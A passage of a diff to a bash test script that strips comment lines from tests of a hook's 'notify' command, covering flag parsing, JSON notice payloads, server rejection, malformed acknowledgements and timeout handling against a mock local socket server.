 cp "$T/agy-seed.json" "$T/agy-dotfiles/settings.json"
 ln -s "$T/agy-dotfiles/settings.json" "$AGYCFG"
@@ -5024,7 +4923,6 @@ ext_raw() { python3 -I -c "import json,sys;print(json.loads(open(sys.argv[1]).re
 
 start_ext_server
 
-# Happy path: minimal notice with defaults.
 now_before="$(python3 -I -c 'import time; print(int(time.time()))')"
 nout="$("$HOOK" notify --source my_script --id "job:1" --kind ci_failed --title "Build failed" 2>"$T/notify.err")"; rc=$?
 now_after="$(python3 -I -c 'import time; print(int(time.time()))')"
@@ -5046,7 +4944,6 @@ assert before + 3600 - 2 <= n['expires_at_unix'] <= after + 3600 + 2, (before, a
 for absent in ('detail', 'worktree', 'url', 'reconcile'):
     assert absent not in n, n" "$raw1" "$now_before" "$now_after"
 
-# Happy path: all optional flags and --flag=value form.
 nout="$("$HOOK" notify --source=ci_bot --id "gh:repo:1:pr:42" --kind info --urgency attention --title "PR #42" --detail "All green" --event-id "evt:42" --ttl 120 --worktree "/tmp/wt" --url "https://github.com/owner/repo/pull/42" --reconcile --timeout 5 2>"$T/notify.err")"; rc=$?
 check "notify full flags: exits 0 with empty stdout and stderr" test $rc -eq 0 -a -z "$nout" -a ! -s "$T/notify.err"
 raw2="$(ext_raw 2)"
@@ -5061,7 +4958,6 @@ assert n['kind'] == 'info' and n['urgency'] == 'attention' and n['title'] == 'PR
 assert n['detail'] == 'All green' and n['worktree'] == '/tmp/wt', n
 assert n['url'] == 'https://github.com/owner/repo/pull/42' and n['reconcile'] is True, n" "$raw2"
 
-# --clear sends notices: [].
 nout="$("$HOOK" notify --source my_script --clear 2>"$T/notify.err")"; rc=$?
 check "notify --clear: exits 0 with empty stdout and stderr" test $rc -eq 0 -a -z "$nout" -a ! -s "$T/notify.err"
 raw3="$(ext_raw 3)"
@@ -5070,19 +4966,16 @@ import json, sys
 d = json.loads(sys.argv[1])
 assert d == {'schema': 'bellhop.external.v1', 'kind': 'snapshot', 'source': 'my_script', 'notices': []}, d" "$raw3"
 
-# Server rejection (ok: false).
 echo reject_disabled > "$EXT_MODE"
 nout="$("$HOOK" notify --source my_script --clear 2>"$T/notify.err")"; rc=$?
 check "notify server rejection (disabled): exits 1 with error on stderr" bash -c "[ $rc -eq 1 ] && [ -z \"\$1\" ] && grep -q 'disabled' '$T/notify.err'" _ "$nout"
 
-# Bare ping / malformed / trailing / oversize / closed ACK replies.
 for mode in ok_bare malformed trailing oversize close; do
   echo "$mode" > "$EXT_MODE"
   nout="$("$HOOK" notify --source my_script --clear 2>"$T/notify.err")"; rc=$?
   check "notify bad ACK ($mode): exits 1 with stderr message" test $rc -eq 1 -a -z "$nout" -a -s "$T/notify.err"
 done
 
-# Bad flags fail with exit 1 without connecting to external.sock.
 echo ok > "$EXT_MODE"
 before_conns="$(ext_conns)"
 for badcase in \
@@ -5101,7 +4994,6 @@ done
 after_conns="$(ext_conns)"
 check "notify bad flags: never opened a socket connection" test "$before_conns" = "$after_conns"
 
-# Stalled peer triggers SIGALRM timeout and exits 124.
 wait_ext_lines "$after_conns" || bad "notify external server died before stall checks"
 lines_before="$(line_count "$EXT_OUT")"
 echo stall > "$EXT_MODE"
